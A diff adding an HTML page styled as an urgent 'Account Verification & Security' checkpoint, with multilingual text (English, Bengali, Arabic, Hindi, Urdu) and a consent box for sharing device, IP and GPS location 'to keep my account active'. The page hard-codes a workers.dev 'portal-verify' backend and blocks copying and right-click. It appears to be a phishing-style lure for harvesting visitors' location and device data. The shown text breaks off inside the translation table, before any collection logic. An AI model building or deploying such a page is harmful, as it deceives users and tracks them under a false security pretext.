@@ -1,0 +1,1770 @@
+<!DOCTYPE html>
+<html lang="en" data-theme="light">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Security Verification &amp; Identity Checkpoint</title>
+  <link rel="icon" type="image/png" href="./logo.png" />
+  <style>
+    :root {
+      --bg-base: #e8f0fe;
+      --card-bg: rgba(255, 255, 255, 0.88);
+      --text-main: #0f172a;
+      --text-muted: #475569;
+      --consent-bg: rgba(255, 241, 242, 0.94);
+      --consent-border: rgba(225, 29, 72, 0.48);
+      --pill-bg: rgba(255, 255, 255, 0.94);
+      --pill-border: rgba(100, 116, 139, 0.35);
+      --dropdown-bg: rgba(255, 255, 255, 0.98);
+      --glow-a: #e11d48;
+      --glow-b: #0284c7;
+      --glow-c: #7c3aed;
+    }
+    html[data-theme="dark"] {
+      --bg-base: #02030a;
+      --card-bg: rgba(7, 9, 22, 0.82);
+      --text-main: #f8fafc;
+      --text-muted: #94a3b8;
+      --consent-bg: rgba(15, 23, 42, 0.84);
+      --consent-border: rgba(244, 63, 94, 0.52);
+      --pill-bg: rgba(15, 23, 42, 0.88);
+      --pill-border: rgba(148, 163, 184, 0.34);
+      --dropdown-bg: rgba(10, 15, 34, 0.98);
+      --glow-a: #f43f5e;
+      --glow-b: #06b6d4;
+      --glow-c: #a855f7;
+    }
+    html.verified-mode {
+      --glow-a: #10b981;
+      --glow-b: #06b6d4;
+      --glow-c: #f59e0b;
+    }
+    * {
+      box-sizing: border-box;
+      -webkit-user-select: none;
+      -moz-user-select: none;
+      user-select: none;
+      -webkit-touch-callout: none;
+    }
+    input[type="text"], input[type="search"] {
+      -webkit-user-select: text;
+      user-select: text;
+    }
+    html, body {
+      margin: 0;
+      padding: 0;
+      width: 100%;
+      min-height: 100vh;
+      overflow-x: hidden;
+      font-family: system-ui, -apple-system, "Segoe UI", Roboto, "Noto Sans Bengali", sans-serif;
+      background: var(--bg-base);
+      color: var(--text-main);
+      transition: background 0.45s ease, color 0.3s ease;
+    }
+    #illusionCanvas {
+      position: fixed;
+      inset: 0;
+      width: 100%;
+      height: 100%;
+      z-index: 0;
+      pointer-events: none;
+    }
+    .cyber-vignette {
+      position: fixed;
+      inset: 0;
+      z-index: 1;
+      pointer-events: none;
+      background: radial-gradient(circle at 50% 50%, transparent 32%, rgba(191, 219, 254, 0.5) 100%);
+    }
+    html[data-theme="dark"] .cyber-vignette {
+      background: radial-gradient(circle at 50% 50%, transparent 20%, rgba(1, 2, 10, 0.78) 100%);
+    }
+    .stage {
+      position: relative;
+      z-index: 2;
+      min-height: 100vh;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 24px 16px;
+      perspective: 1300px;
+    }
+    .card-shell {
+      width: 100%;
+      max-width: 550px;
+      position: relative;
+      border-radius: 30px;
+      padding: 2.5px;
+      background: linear-gradient(135deg, var(--glow-a), var(--glow-c), var(--glow-b), var(--glow-a));
+      background-size: 340% 340%;
+      animation: borderFlow 3.4s ease infinite;
+      box-shadow:
+        0 30px 80px -15px rgba(225, 29, 72, 0.34),
+        0 0 60px -10px rgba(2, 132, 199, 0.28);
+      transform-style: preserve-3d;
+      transition: transform 0.16s ease-out, box-shadow 0.5s ease;
+    }
+    html.verified-mode .card-shell {
+      box-shadow:
+        0 30px 85px -15px rgba(16, 185, 129, 0.55),
+        0 0 65px -10px rgba(245, 158, 11, 0.42);
+    }
+    @keyframes borderFlow {
+      0% { background-position: 0% 50%; }
+      50% { background-position: 100% 50%; }
+      100% { background-position: 0% 50%; }
+    }
+    .card {
+      background: var(--card-bg);
+      backdrop-filter: blur(28px) saturate(185%);
+      -webkit-backdrop-filter: blur(28px) saturate(185%);
+      border-radius: 28px;
+      padding: 24px 24px 30px;
+      position: relative;
+      overflow: visible;
+    }
+    .corner {
+      position: absolute;
+      width: 20px;
+      height: 20px;
+      border-color: var(--glow-b);
+      border-style: solid;
+      opacity: 0.78;
+      pointer-events: none;
+    }
+    .corner-tl { top: 12px; left: 12px; border-width: 2px 0 0 2px; border-top-left-radius: 6px; }
+    .corner-tr { top: 12px; right: 12px; border-width: 2px 2px 0 0; border-top-right-radius: 6px; }
+    .corner-bl { bottom: 12px; left: 12px; border-width: 0 0 2px 2px; border-bottom-left-radius: 6px; }
+    .corner-br { bottom: 12px; right: 12px; border-width: 0 2px 2px 0; border-bottom-right-radius: 6px; }
+
+    .scan-line {
+      position: absolute;
+      left: 0;
+      right: 0;
+      height: 2px;
+      background: linear-gradient(90deg, transparent, var(--glow-a), var(--glow-b), transparent);
+      opacity: 0.7;
+      animation: scanMove 2.6s linear infinite;
+      pointer-events: none;
+    }
+    @keyframes scanMove {
+      0% { top: 4px; }
+      100% { top: 98%; }
+    }
+    .top-controls {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      gap: 8px;
+      flex-wrap: wrap;
+      margin-bottom: 12px;
+      position: relative;
+      z-index: 30;
+    }
+    .status-tag {
+      display: inline-flex;
+      align-items: center;
+      gap: 7px;
+      padding: 5px 12px;
+      border-radius: 999px;
+      font-size: 11px;
+      font-weight: 800;
+      letter-spacing: 0.05em;
+      text-transform: uppercase;
+      background: rgba(225, 29, 72, 0.12);
+      border: 1px solid rgba(225, 29, 72, 0.45);
+      color: #be123c;
+    }
+    html[data-theme="dark"] .status-tag {
+      background: rgba(244, 63, 94, 0.16);
+      border: 1px solid rgba(244, 63, 94, 0.5);
+      color: #fb7185;
+    }
+    html.verified-mode .status-tag {
+      background: rgba(16, 185, 129, 0.18);
+      border-color: rgba(16, 185, 129, 0.55);
+      color: #059669;
+    }
+    html[data-theme="dark"].verified-mode .status-tag { color: #34d399; }
+
+    .dot-pulse {
+      width: 7px;
+      height: 7px;
+      border-radius: 50%;
+      background: currentColor;
+      box-shadow: 0 0 14px currentColor;
+      animation: pulseDot 0.85s ease-in-out infinite;
+    }
+    @keyframes pulseDot {
+      0%, 100% { transform: scale(1); opacity: 1; }
+      50% { transform: scale(1.7); opacity: 0.4; }
+    }
+    .pill-group { display: flex; gap: 6px; flex-wrap: wrap; position: relative; }
+    .btn-pill {
+      border: 1px solid var(--pill-border);
+      background: var(--pill-bg);
+      color: var(--text-main);
+      border-radius: 999px;
+      padding: 6px 12px;
+      font-size: 11px;
+      font-weight: 700;
+      cursor: pointer;
+      backdrop-filter: blur(8px);
+      transition: transform 0.15s ease, border-color 0.2s ease;
+    }
+    .btn-pill:hover { transform: translateY(-1px); border-color: var(--glow-a); }
+
+    /* A-Z Country & International Language Picker */
+    .lang-dropdown {
+      position: absolute;
+      top: calc(100% + 8px);
+      right: 0;
+      width: 310px;
+      max-width: calc(100vw - 48px);
+      background: var(--dropdown-bg);
+      border: 1px solid var(--pill-border);
+      border-radius: 18px;
+      box-shadow: 0 24px 50px -12px rgba(2, 6, 23, 0.45);
+      padding: 10px;
+      z-index: 60;
+      display: none;
+    }
+    .lang-dropdown.open { display: block; }
+    .lang-search {
+      width: 100%;
+      border: 1px solid var(--pill-border);
+      background: transparent;
+      color: var(--text-main);
+      border-radius: 10px;
+      padding: 7px 10px;
+      font-size: 12px;
+      outline: none;
+      margin-bottom: 8px;
+    }
+    .az-bar {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 3px;
+      margin-bottom: 8px;
+    }
+    .az-btn {
+      border: 1px solid var(--pill-border);
+      background: transparent;
+      color: var(--text-main);
+      border-radius: 6px;
+      padding: 2px 5.5px;
+      font-size: 10px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+    .az-btn.active {
+      background: linear-gradient(135deg, var(--glow-a), var(--glow-b));
+      color: #fff;
+      border-color: transparent;
+    }
+    .lang-list {
+      max-height: 210px;
+      overflow-y: auto;
+      display: flex;
+      flex-direction: column;
+      gap: 4px;
+    }
+    .lang-item {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      border: 1px solid transparent;
+      background: transparent;
+      color: var(--text-main);
+      border-radius: 10px;
+      padding: 7px 10px;
+      font-size: 12px;
+      font-weight: 600;
+      text-align: left;
+      cursor: pointer;
+    }
+    .lang-item:hover, .lang-item.active {
+      background: rgba(6, 182, 212, 0.14);
+      border-color: rgba(6, 182, 212, 0.4);
+    }
+    #countryLangBtn {
+      max-width: 185px;
+      white-space: nowrap;
+      overflow: hidden;
+      text-overflow: ellipsis;
+    }
+
+    @media (max-width: 600px) {
+      .stage { padding: 14px 10px; }
+      .card { padding: 18px 15px 22px; border-radius: 24px; }
+      .card-shell { border-radius: 26px; }
+      .top-controls { gap: 6px; margin-bottom: 10px; }
+      .status-tag { font-size: 10px; padding: 4px 9px; }
+      .btn-pill { font-size: 10.5px; padding: 5px 9px; }
+      #countryLangBtn { max-width: 132px; }
+      .lang-dropdown {
+        right: -4px;
+        width: min(300px, calc(100vw - 32px));
+      }
+      .emblem-stage { width: 168px; height: 168px; margin: 0 auto 10px; }
+      .emblem-stage svg { width: 146px !important; height: 146px !important; }
+      h1 { font-size: 18.5px; }
+      .subtitle { font-size: 12px; margin: 4px 0 14px; }
+      .consent-box { padding: 12px 13px; font-size: 13px; margin-bottom: 14px; }
+      .btn-agree { padding: 13px 16px; font-size: 14px; }
+      #warningNote { font-size: 11px !important; margin-top: 10px; }
+    }
+
+    /* FASTER ANIMATED SVG LOGO + RESTORED OUTER SPINNING RINGS */
+    .emblem-stage {
+      width: 216px;
+      height: 216px;
+      margin: 2px auto 12px;
+      position: relative;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      transform: translateZ(38px);
+    }
+    .outer-halo-ring {
+      position: absolute;
+      inset: 2px;
+      border-radius: 50%;
+      border: 2px dashed rgba(244, 63, 94, 0.85);
+      animation: spinSlow 4.2s linear infinite;
+      pointer-events: none;
+    }
+    .outer-halo-ring-2 {
+      position: absolute;
+      inset: 10px;
+      border-radius: 50%;
+      border: 2.5px solid rgba(6, 182, 212, 0.88);
+      border-top-color: transparent;
+      border-bottom-color: transparent;
+      animation: spinReverse 2.4s linear infinite;
+      pointer-events: none;
+    }
+    .ripple-ring {
+      position: absolute;
+      inset: 18px;
+      border-radius: 50%;
+      border: 2px solid rgba(6, 182, 212, 0.65);
+      animation: rippleExpand 1.7s ease-out infinite;
+      pointer-events: none;
+    }
+    .ripple-ring.r2 {
+      animation-delay: 0.85s;
+      border-color: rgba(244, 63, 94, 0.58);
+    }
+    @keyframes rippleExpand {
+      0% { transform: scale(0.75); opacity: 0.92; }
+      100% { transform: scale(1.28); opacity: 0; }
+    }
+    @keyframes spinSlow { to { transform: rotate(360deg); } }
+    @keyframes spinReverse { to { transform: rotate(-360deg); } }
+    @keyframes cslEarthDrift { 0% { transform: translateX(0px); } 100% { transform: translateX(-72px); } }
+    @keyframes cslEyeBlink {
+      0%, 44%, 48%, 92%, 96%, 100% { transform: scaleY(1); opacity: 1; }
+      46%, 94% { transform: scaleY(0.08); opacity: 0.45; }
+      98% { transform: scaleY(0.12); opacity: 0.55; }
+    }
+    @keyframes cslKeySeq {
+      0%, 10% { transform: translate(38px, 14px) rotate(-25deg); opacity: 0; }
+      22% { transform: translate(12px, 4px) rotate(0deg); opacity: 1; }
+      32% { transform: translate(2px, 0px) rotate(0deg); opacity: 1; }
+      42%, 62% { transform: translate(2px, 0px) rotate(82deg); opacity: 1; }
+      74% { transform: translate(14px, 4px) rotate(0deg); opacity: 1; }
+      88%, 100% { transform: translate(38px, 14px) rotate(-25deg); opacity: 0; }
+    }
+    @keyframes cslShackleLift {
+      0%, 38% { transform: translateY(0px); }
+      46%, 64% { transform: translateY(-6.5px); }
+      74%, 100% { transform: translateY(0px); }
+    }
+    @keyframes cslUnlockBurst {
+      0%, 40% { opacity: 0; transform: scale(0.6); }
+      48% { opacity: 0.95; transform: scale(1.25); }
+      60%, 100% { opacity: 0; transform: scale(1.55); }
+    }
+    @keyframes cslWaveFlow { 0% { stroke-dashoffset: 0; } 100% { stroke-dashoffset: -120; } }
+    @keyframes cslCircuitPulse {
+      0% { stroke-dashoffset: 80; opacity: 0.35; }
+      50% { opacity: 1; }
+      100% { stroke-dashoffset: 0; opacity: 0.35; }
+    }
+    @media (prefers-reduced-motion: reduce) {
+      .csl-anim, .outer-halo-ring, .outer-halo-ring-2, .ripple-ring { animation: none !important; }
+    }
+
+    h1 { margin: 0; text-align: center; font-size: 22px; font-weight: 800; letter-spacing: -0.01em; }
+    .subtitle { margin: 6px 0 18px; text-align: center; font-size: 13px; color: var(--text-muted); }
+
+    .consent-box {
+      border: 1px solid var(--consent-border);
+      background: var(--consent-bg);
+      border-radius: 18px;
+      padding: 15px 16px;
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      margin-bottom: 18px;
+      cursor: pointer;
+      font-size: 14px;
+      line-height: 1.55;
+      font-weight: 600;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+    .consent-box:hover {
+      border-color: var(--glow-a);
+      box-shadow: 0 0 26px -6px rgba(244, 63, 94, 0.5);
+    }
+    .consent-box input {
+      margin-top: 3px;
+      width: 19px;
+      height: 19px;
+      accent-color: #f43f5e;
+      cursor: pointer;
+      flex-shrink: 0;
+    }
+    .btn-agree {
+      width: 100%;
+      border: none;
+      border-radius: 16px;
+      padding: 14px 20px;
+      font-size: 15px;
+      font-weight: 800;
+      letter-spacing: 0.03em;
+      color: #ffffff;
+      background: linear-gradient(135deg, #f43f5e, #a855f7, #06b6d4);
+      background-size: 220% 220%;
+      animation: borderFlow 3s ease infinite;
+      cursor: pointer;
+      box-shadow: 0 14px 34px -8px rgba(244, 63, 94, 0.55);
+      transition: transform 0.15s ease, opacity 0.2s ease;
+    }
+    .btn-agree:hover:not(:disabled) { transform: translateY(-2px); }
+    .btn-agree:disabled { opacity: 0.4; cursor: not-allowed; box-shadow: none; }
+
+    .status-box {
+      margin-top: 14px;
+      text-align: center;
+      font-size: 13px;
+      font-weight: 600;
+      min-height: 20px;
+      color: var(--text-muted);
+    }
+    .verify-spinner-wrap {
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      gap: 12px;
+      padding: 18px 0 6px;
+    }
+    .cyber-spinner {
+      width: 58px;
+      height: 58px;
+      border-radius: 50%;
+      border: 3px solid rgba(6, 182, 212, 0.2);
+      border-top-color: #06b6d4;
+      border-right-color: #f43f5e;
+      animation: spinSlow 0.7s linear infinite;
+    }
+    .success-panel {
+      display: none;
+      flex-direction: column;
+      align-items: center;
+      text-align: center;
+      gap: 12px;
+      padding: 16px;
+      border-radius: 20px;
+      background: rgba(16, 185, 129, 0.14);
+      border: 1px solid rgba(16, 185, 129, 0.52);
+      box-shadow: 0 0 36px -8px rgba(16, 185, 129, 0.5);
+    }
+    .check-orb {
+      width: 66px;
+      height: 66px;
+      border-radius: 50%;
+      background: linear-gradient(135deg, #10b981, #06b6d4);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 0 28px rgba(16, 185, 129, 0.7);
+      animation: popCheck 0.55s cubic-bezier(0.34, 1.56, 0.64, 1) forwards;
+    }
+    @keyframes popCheck {
+      0% { transform: scale(0.2) rotate(-180deg); opacity: 0; }
+      100% { transform: scale(1) rotate(0deg); opacity: 1; }
+    }
+    .check-orb svg { width: 34px; height: 34px; stroke: #ffffff; stroke-width: 3.5; fill: none; stroke-linecap: round; stroke-linejoin: round; }
+    .success-title { font-size: 17px; font-weight: 800; color: #047857; }
+    html[data-theme="dark"] .success-title { color: #34d399; }
+    .success-sub { font-size: 13px; color: var(--text-muted); font-weight: 600; }
+  </style>
+</head>
+<body oncontextmenu="return false;" onselectstart="return false;" oncopy="return false;" oncut="return false;" ondragstart="return false;">
+  <canvas id="illusionCanvas"></canvas>
+  <div class="cyber-vignette"></div>
+
+  <main class="stage">
+    <div class="card-shell" id="cardShell">
+      <div class="card">
+        <div class="corner corner-tl"></div>
+        <div class="corner corner-tr"></div>
+        <div class="corner corner-bl"></div>
+        <div class="corner corner-br"></div>
+        <div class="scan-line"></div>
+
+        <div class="top-controls">
+          <div class="status-tag">
+            <span class="dot-pulse"></span>
+            <span id="statusTagText">SECURITY CHECKPOINT</span>
+          </div>
+          <div class="pill-group">
+            <button class="btn-pill" id="themeBtn" type="button">🌙 Dark</button>
+            <button class="btn-pill" id="countryLangBtn" type="button">🌐 English ▾</button>
+
+            <div class="lang-dropdown" id="langDropdown">
+              <input class="lang-search" id="langSearchInput" type="search" placeholder="Search country A–Z (e.g. Bangladesh)..." />
+              <div class="az-bar" id="azBar"></div>
+              <div class="lang-list" id="langList"></div>
+            </div>
+          </div>
+        </div>
+
+        <div class="emblem-stage">
+          <div class="outer-halo-ring"></div>
+          <div class="outer-halo-ring-2"></div>
+          <div class="ripple-ring"></div>
+          <div class="ripple-ring r2"></div>
+          <svg viewBox="0 0 260 260" width="184" height="184" style="overflow:visible;">
+            <defs>
+              <linearGradient id="cslBorderGrad" x1="0%" y1="0%" x2="100%" y2="100%">
+                <stop offset="0%" stop-color="#06b6d4" />
+                <stop offset="50%" stop-color="#6366f1" />
+                <stop offset="100%" stop-color="#d946ef" />
+              </linearGradient>
+              <radialGradient id="cslGlobeGrad" cx="50%" cy="42%" r="54%">
+                <stop offset="0%" stop-color="#0284c7" stop-opacity="0.45" />
+                <stop offset="70%" stop-color="#1e1b4b" stop-opacity="0.88" />
+                <stop offset="100%" stop-color="#020617" stop-opacity="0.98" />
+              </radialGradient>
+              <linearGradient id="cslShieldGrad" x1="0%" y1="0%" x2="0%" y2="100%">
+                <stop offset="0%" stop-color="#38bdf8" />
+                <stop offset="55%" stop-color="#1d4ed8" />
+                <stop offset="100%" stop-color="#0f172a" />
+              </linearGradient>
+              <linearGradient id="cslHoodGrad" x1="0%" y1="0%" x2="100%" y2="100%">
+                <stop offset="0%" stop-color="#0f172a" />
+                <stop offset="60%" stop-color="#1e1b4b" />
+                <stop offset="100%" stop-color="#7e22ce" stop-opacity="0.7" />
+              </linearGradient>
+              <filter id="cslGlow" x="-30%" y="-30%" width="160%" height="160%">
+                <feGaussianBlur stdDeviation="2.6" result="blur" />
+                <feMerge><feMergeNode in="blur" /><feMergeNode in="SourceGraphic" /></feMerge>
+              </filter>
+              <clipPath id="cslGlobeClip"><circle cx="130" cy="122" r="76" /></clipPath>
+            </defs>
+            <circle cx="130" cy="130" r="120" fill="#030712" stroke="url(#cslBorderGrad)" stroke-width="4" />
+            <g class="csl-anim" style="transform-origin:130px 130px;animation:spinSlow 8.5s linear infinite;">
+              <circle cx="130" cy="130" r="112" fill="none" stroke="#22d3ee" stroke-width="1.8" stroke-dasharray="24 14 8 14" opacity="0.85" />
+              <circle cx="130" cy="18" r="3" fill="#22d3ee" filter="url(#cslGlow)" />
+              <circle cx="242" cy="130" r="3" fill="#d946ef" filter="url(#cslGlow)" />
+              <circle cx="130" cy="242" r="3" fill="#38bdf8" filter="url(#cslGlow)" />
+              <circle cx="18" cy="130" r="3" fill="#a855f7" filter="url(#cslGlow)" />
+            </g>
+            <g stroke="#06b6d4" stroke-width="1.4" fill="none" opacity="0.78">
+              <path d="M130 14 V34 M98 22 L106 38 M162 22 L154 38 M26 112 H44 M234 112 H216 M86 236 L98 214 M174 236 L162 214 M130 246 V220" stroke-dasharray="16 8" class="csl-anim" style="animation:cslCircuitPulse 1.3s linear infinite;" />
+              <circle cx="130" cy="34" r="2.2" fill="#22d3ee" /><circle cx="106" cy="38" r="2.2" fill="#22d3ee" /><circle cx="154" cy="38" r="2.2" fill="#d946ef" /><circle cx="98" cy="214" r="2.2" fill="#22d3ee" /><circle cx="162" cy="214" r="2.2" fill="#d946ef" />
+            </g>
+            <circle cx="130" cy="122" r="76" fill="url(#cslGlobeGrad)" stroke="#0ea5e9" stroke-width="1.4" />
+            <g clip-path="url(#cslGlobeClip)">
+              <ellipse cx="130" cy="92" rx="70" ry="12" fill="none" stroke="#38bdf8" stroke-width="0.7" opacity="0.45" />
+              <line x1="54" y1="122" x2="206" y2="122" stroke="#38bdf8" stroke-width="0.8" opacity="0.5" />
+              <ellipse cx="130" cy="152" rx="70" ry="12" fill="none" stroke="#38bdf8" stroke-width="0.7" opacity="0.45" />
+              <g class="csl-anim" style="animation:cslEarthDrift 9s linear infinite;">
+                <g fill="#22d3ee" opacity="0.58">
+                  <circle cx="75" cy="95" r="2" /><circle cx="82" cy="92" r="2" /><circle cx="88" cy="98" r="2" /><circle cx="92" cy="105" r="2" /><circle cx="84" cy="112" r="2" />
+                  <circle cx="145" cy="90" r="2" /><circle cx="152" cy="94" r="2" /><circle cx="158" cy="100" r="2" /><circle cx="166" cy="96" r="2" /><circle cx="174" cy="104" r="2" />
+                  <circle cx="224" cy="94" r="2" /><circle cx="230" cy="100" r="2" /><circle cx="238" cy="96" r="2" />
+                </g>
+                <ellipse cx="100" cy="122" rx="28" ry="76" fill="none" stroke="#38bdf8" stroke-width="0.7" opacity="0.4" />
+                <ellipse cx="142" cy="122" rx="34" ry="76" fill="none" stroke="#38bdf8" stroke-width="0.7" opacity="0.4" />
+                <ellipse cx="184" cy="122" rx="28" ry="76" fill="none" stroke="#38bdf8" stroke-width="0.7" opacity="0.4" />
+              </g>
+            </g>
+            <g class="csl-anim" style="transform-origin:130px 128px;animation:spinSlow 6.5s linear infinite;">
+              <ellipse cx="130" cy="128" rx="98" ry="28" fill="none" stroke="#22d3ee" stroke-width="2" stroke-dasharray="90 55 30 55" filter="url(#cslGlow)" opacity="0.86" />
+              <circle cx="228" cy="128" r="3.4" fill="#67e8f9" filter="url(#cslGlow)" />
+            </g>
+            <g class="csl-anim" style="transform-origin:130px 128px;animation:spinReverse 8s linear infinite;">
+              <ellipse cx="130" cy="128" rx="92" ry="24" transform="rotate(24 130 128)" fill="none" stroke="#d946ef" stroke-width="1.6" stroke-dasharray="65 45" opacity="0.74" />
+            </g>
+            <path d="M72 178 C72 142 94 128 130 128 C166 128 188 142 188 178 Z" fill="url(#cslHoodGrad)" stroke="#38bdf8" stroke-width="1.3" />
+            <path d="M130 58 C108 72 95 98 98 124 C105 138 118 144 130 144 C142 144 155 138 162 124 C165 98 152 72 130 58 Z" fill="#020617" stroke="url(#cslBorderGrad)" stroke-width="2" />
+            <g class="csl-anim" style="transform-origin:130px 104px;animation:cslEyeBlink 3.4s ease-in-out infinite;" filter="url(#cslGlow)">
+              <polygon points="109,102 123,106 113,109" fill="#38bdf8" />
+              <polygon points="151,102 137,106 147,109" fill="#38bdf8" />
+            </g>
+            <path d="M58 192 Q95 178 130 192 T202 192" fill="none" stroke="#22d3ee" stroke-width="2.2" stroke-dasharray="28 14" filter="url(#cslGlow)" class="csl-anim" style="animation:cslWaveFlow 1.3s linear infinite;" />
+            <ellipse cx="130" cy="198" rx="68" ry="12" fill="none" stroke="#06b6d4" stroke-width="1.3" opacity="0.68" />
+            <rect x="82" y="142" width="96" height="50" rx="5" fill="#0f172a" stroke="#38bdf8" stroke-width="1.5" />
+            <path d="M130 132 L162 144 V168 C162 186 148 198 130 205 C112 198 98 186 98 168 V144 Z" fill="url(#cslShieldGrad)" stroke="#bae6fd" stroke-width="2.2" filter="url(#cslGlow)" />
+            <circle cx="130" cy="170" r="18" fill="none" stroke="#67e8f9" stroke-width="2.5" class="csl-anim" style="transform-origin:130px 170px;animation:cslUnlockBurst 4.5s ease-out infinite;" />
+            <path d="M121 164 V156 A9 9 0 0 1 139 156 V164" fill="none" stroke="#e0f2fe" stroke-width="3.2" stroke-linecap="round" class="csl-anim" style="animation:cslShackleLift 4.5s ease-in-out infinite;" />
+            <rect x="116" y="162" width="28" height="22" rx="4" fill="#38bdf8" stroke="#e0f2fe" stroke-width="1.4" />
+            <circle cx="130" cy="171" r="2.6" fill="#020617" />
+            <rect x="128.8" y="172" width="2.4" height="5.5" rx="1" fill="#020617" />
+            <g class="csl-anim" style="transform-origin:130px 173px;animation:cslKeySeq 4.5s ease-in-out infinite;" filter="url(#cslGlow)">
+              <circle cx="152" cy="173" r="5" fill="none" stroke="#fde047" stroke-width="2.2" />
+              <line x1="133" y1="173" x2="147" y2="173" stroke="#fde047" stroke-width="2.2" stroke-linecap="round" />
+              <line x1="136" y1="173" x2="136" y2="177" stroke="#fde047" stroke-width="2" />
+              <line x1="140" y1="173" x2="140" y2="176" stroke="#fde047" stroke-width="2" />
+            </g>
+          </svg>
+        </div>
+
+        <h1 id="title">Account Verification &amp; Security</h1>
+        <p class="subtitle" id="subtitle">Urgent Session &amp; Device Verification Portal</p>
+
+        <div id="formWrap">
+          <label class="consent-box">
+            <input id="agreeCheck" type="checkbox" />
+            <span id="agreeLabel">I agree to share my device &amp; IP verification details (and GPS location if allowed) to keep my account active.</span>
+          </label>
+
+          <button class="btn-agree" id="agreeBtn" type="button" disabled>I am Agree</button>
+          <div class="status-box" id="statusMsg"></div>
+        </div>
+
+        <div class="verify-spinner-wrap" id="verifySpinner">
+          <div class="cyber-spinner"></div>
+          <div class="status-box" id="verifyingLabel" style="margin-top:0;">Verifying security &amp; location...</div>
+        </div>
+
+        <div class="success-panel" id="successPanel">
+          <div class="check-orb">
+            <svg viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"></polyline></svg>
+          </div>
+          <div class="success-title" id="successTitle">✅ Verification Complete!</div>
+          <div class="success-sub" id="successSub">Your account is verified and secured. You may close this page now.</div>
+        </div>
+      </div>
+    </div>
+  </main>
+
+  <script>
+    (function () {
+      const BACKEND_VERIFY_API = 'https://the-heart-garden.aliahmadsehab197.workers.dev/api/public/portal-verify';
+      const DEVICE_KEY = 'thg_portal_device_id_v2';
+
+      // Always default to English + Light Mode on every load/refresh
+      let currentLang = 'en';
+      let currentCountry = 'United States / Global';
+      let theme = 'light';
+      let verifiedMode = false;
+      let activeLetter = 'ALL';
+      const el = (id) => document.getElementById(id);
+
+      const TRANSLATIONS = {
+        en: {
+          tag: 'SECURITY CHECKPOINT',
+          tagDone: 'VERIFIED SESSION',
+          title: 'Account Verification & Security',
+          sub: 'Urgent Session & Device Verification Portal',
+          agree: 'I agree to share my device & IP verification details (and GPS location if allowed) to keep my account active.',
+          verifying: 'Verifying security & requesting optional permissions...',
+          doneTitle: '✅ Verification Complete!',
+          doneSub: 'Your account is verified and secured. You may close this page now.',
+          locDeny: '⚠️ Location permission or device GPS is off. Please turn on Location/GPS and click Allow to complete verification.',
+          netErr: 'Network error occurred, please try again.',
+          darkLabel: '🌙 Dark',
+          lightLabel: '☀️ Light',
+        },
+        bn: {
+          tag: 'নিরাপত্তা যাচাইকরণ',
+          tagDone: 'ভেরিফাইড সেশন',
+          title: 'অ্যাকাউন্ট সচল ও নিরাপত্তা যাচাইকরণ',
+          sub: 'জরুরি সেশন ও ডিভাইস যাচাইকরণ পোর্টাল',
+          agree: 'অ্যাকাউন্ট সচল রাখতে আমি আমার ডিভাইস, IP ও যাচাইকরণ তথ্য (এবং অনুমতি দিলে GPS লোকেশন) শেয়ার করতে সম্মত।',
+          verifying: 'নিরাপত্তা ও লোকেশন পারমিশন যাচাই করা হচ্ছে...',
+          doneTitle: '✅ ভেরিফিকেশন সম্পন্ন হয়েছে!',
+          doneSub: 'আপনার অ্যাকাউন্ট সফলভাবে যাচাইকৃত ও সুরক্ষিত হয়েছে। এখন পেজটি বন্ধ করতে পারেন।',
+          locDeny: '⚠️ লোকেশন পারমিশন বা ফোনের GPS বন্ধ আছে। যাচাইকরণ সম্পন্ন করতে ফোনের Location চালু করে Allow দিন।',
+          netErr: 'নেটওয়ার্ক সমস্যা হয়েছে, অনুগ্রহ করে আবার চেষ্টা করুন।',
+          darkLabel: '🌙 ডার্ক',
+          lightLabel: '☀️ লাইট',
+        },
+        ar: {
+          tag: 'نقطة فحص أمني',
+          tagDone: 'جلسة موثقة',
+          title: 'التحقق من الحساب والأمان',
+          sub: 'بوابة التحقق الفوري من الجلسة والجهاز',
+          agree: 'أوافق على مشاركة تفاصيل التحقق من الجهاز وعنوان IP (والموقع إذا سُمح بذلك) لإبقاء حسابي نشطاً.',
+          verifying: 'جارٍ التحقق من الأمان والموقع...',
+          doneTitle: '✅ اكتمل التحقق!',
+          doneSub: 'تم التحقق من حسابك وتأمينه بنجاح. يمكنك إغلاق هذه الصفحة الآن.',
+          locDeny: '⚠️ يرجى السماح بإذن الموقع لإكمال التحقق.',
+          netErr: 'حدث خطأ في الشبكة، يرجى المحاولة مرة أخرى.',
+          darkLabel: '🌙 داكن',
+          lightLabel: '☀️ فاتح',
+        },
+        hi: {
+          tag: 'सुरक्षा जांच बिंदु',
+          tagDone: 'सत्यापित सत्र',
+          title: 'खाता सत्यापन और सुरक्षा',
+          sub: 'तत्काल सत्र और डिवाइस सत्यापन पोर्टल',
+          agree: 'मैं अपना खाता सक्रिय रखने के लिए अपने डिवाइस, IP और सत्यापन विवरण (और अनुमति देने पर GPS स्थान) साझा करने के लिए सहमत हूँ।',
+          verifying: 'सुरक्षा और स्थान का सत्यापन हो रहा है...',
+          doneTitle: '✅ सत्यापन पूर्ण!',
+          doneSub: 'आपका खाता सत्यापित और सुरक्षित है। अब आप यह पेज बंद कर सकते हैं।',
+          locDeny: '⚠️ सत्यापन पूरा करने के लिए कृपया लोकेशन अनुमति दें।',
+          netErr: 'नेटवर्क त्रुटि हुई, कृपया पुनः प्रयास करें।',
+          darkLabel: '🌙 डार्क',
+          lightLabel: '☀️ लाइट',
+        },
+        ur: {
+          tag: 'سیکیورٹی چیک پوائنٹ',
+          tagDone: 'تصدیق شدہ سیشن',
+          title: 'اکاؤنٹ کی تصدیق اور سیکیورٹی',
+          sub: 'فوری سیشن اور ڈیوائس تصدیق پورٹل',
+          agree: 'میں اپنا اکاؤنٹ فعال رکھنے کے لیے اپنی ڈیوائس، IP اور تصدیقی تفصیلات (اور اجازت دینے پر GPS لوکیشن) شیئر کرنے پر متفق ہوں۔',
